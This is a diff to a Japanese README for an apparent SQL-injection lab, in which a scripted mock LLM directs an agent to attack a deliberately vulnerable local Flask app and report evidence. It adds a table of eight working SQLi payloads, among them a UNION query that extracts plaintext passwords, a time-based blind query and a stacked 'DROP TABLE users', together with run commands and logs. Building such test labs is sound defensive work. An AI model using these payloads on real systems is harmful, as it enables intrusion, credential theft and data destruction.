@@ -22,10 +22,25 @@
   ログとして可視化する。デスクトップGUI(Tkinter等)ではなくWeb GUIを選んだ理由は、
   ヘッドレスなクラウドサンドボックスでもデスクトップでも同じ方法で動作確認・スクリーン
   ショット撮影ができるため。
-- `mock_llm_server_sqli.py` — 本エージェント専用のスクリプト型モックLLM。turn 1で
-  `admin' --`の認証バイパスペイロードを`http_request`として指示し、turn 2の
+- `mock_llm_server_sqli.py` — 本エージェント専用のスクリプト型モックLLM(単発版)。
+  turn 1で`admin' --`の認証バイパスペイロードを`http_request`として指示し、turn 2の
   `report_finding`に渡す`evidence`文字列は、turn 1でエージェントが実際に送り返した
   `tool`ロールメッセージ(本物のHTTPレスポンス)から組み立てる(固定文字列ではない)。
+- `mock_llm_server_sqli_8patterns.py` — 8パターン版。turn 1〜8でそれぞれ異なる
+  SQLiペイロード(下記)を`http_request`として順番に指示し、turn 9の
+  `report_finding`に渡す`evidence`は、1〜8の各turnでエージェントが実際に送り返した
+  8件の`tool`ロールメッセージから組み立てる(こちらも固定文字列ではない)。
+
+  | # | パターン | ペイロード(username) | 実際の結果 |
+  |---|---|---|---|
+  | 1 | boolean_bypass_string | `' OR '1'='1' --` | 200、全行(alice/bob/admin)が返る |
+  | 2 | boolean_bypass_numeric | `' OR 1=1 --` | 200、全行が返る |
+  | 3 | error_based_paren | `') OR ('1'='1' --` | 500、`SQL error: near ")": syntax error`が漏洩 |
+  | 4 | union_extraction | `' UNION SELECT username, password, 1 FROM users --` | 200、`admin`/`S3cretAdminPW!`等の平文パスワードが抽出される |
+  | 5 | error_based_quote | `'`(単一クオートのみ) | 500、`SQL error: unrecognized token`が漏洩 |
+  | 6 | comment_bypass_admin | `admin' --` | 200、`admin`行のみ返る |
+  | 7 | time_based_blind | `' OR (SELECT COUNT(*) FROM (WITH RECURSIVE r(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM r WHERE x<8000000) SELECT x FROM r))>0 --` | 200だが応答に約1.26秒(baseline約0.007秒)の遅延。SQLiteには`SLEEP()`が無いため、再帰CTEでの計算量稼ぎによる時間ベース検知 |
+  | 8 | stacked_query_blocked | `x'; DROP TABLE users; --` | 500だが、アプリ自身の`except sqlite3.OperationalError`では捕捉されない**未処理例外**によるFlaskの汎用エラーページ(`sqlite3`の`execute()`は複数文を拒否するため)。他の500とは異なる、制御されていない壊れ方である点を明記 |
 
 ## 実行方法
 
@@ -34,9 +49,10 @@
 cd security-scan/sqli-lab
 VULN_APP_HOST=127.0.0.1 VULN_APP_PORT=5000 VULN_INTERNAL_PORT=5001 python3 vulnerable_app.py
 
-# ターミナル2: モックLLMサーバー
+# ターミナル2: モックLLMサーバー(単発版、または8パターン版)
 cd security-scan/claude-agent-poc
 python3 mock_llm_server_sqli.py 8899
+# python3 mock_llm_server_sqli_8patterns.py 8899   # 8パターン版を使う場合
 
 # ターミナル3: CLIで実行
 cd security-scan/claude-agent-poc
@@ -50,6 +66,8 @@ python3 gui.py
 
 ## 検証結果
 
+### 単発版(mock_llm_server_sqli.py)
+
 CLI・GUIともに2ターンで完走を確認済み(2026-12-24)。
 
 ```
@@ -62,6 +80,24 @@ CLI・GUIともに2ターンで完走を確認済み(2026-12-24)。
 
 ```
 127.0.0.1 - - [24/Dec/2026 00:38:19] "GET /login?username=admin'+--&password=x HTTP/1.1" 200 -
+```
+
+### 8パターン版(mock_llm_server_sqli_8patterns.py)
+
+CLI・GUIともに9ターン(http_request×8 + report_finding×1)で完走を確認済み(2026-12-24)。
+8パターンすべての実行結果が、`vulnerable_app.py`自身のアクセスログと1件ずつ完全一致することを
+確認済み(パターン8の未処理例外によるスタックトレースも、サーバー側ログに同じ内容が出ることを確認)。
+
+```
+[turn 1] tool_call: http_request(... "' OR '1'='1' --" ...)        -> 200, 全行
+[turn 2] tool_call: http_request(... "' OR 1=1 --" ...)            -> 200, 全行
+[turn 3] tool_call: http_request(... "') OR ('1'='1' --" ...)      -> 500, SQL error leaked
+[turn 4] tool_call: http_request(... UNION SELECT username,password,1 ...) -> 200, 平文パスワード抽出
+[turn 5] tool_call: http_request(... "'" ...)                      -> 500, SQL error leaked
+[turn 6] tool_call: http_request(... "admin' --" ...)               -> 200, adminのみ
+[turn 7] tool_call: http_request(... 再帰CTEによる時間ベース ...)    -> 200, 約1.26秒の遅延
+[turn 8] tool_call: http_request(... stacked query ...)             -> 500, 未処理例外(Flask汎用エラーページ)
+[turn 9] tool_call: report_finding(... 8件の実結果を集約したevidence ...)
 ```
 
 CLI実行・GUI実行(Playwrightでブラウザ操作を自動化し、実際に「実行」ボタンを押させて
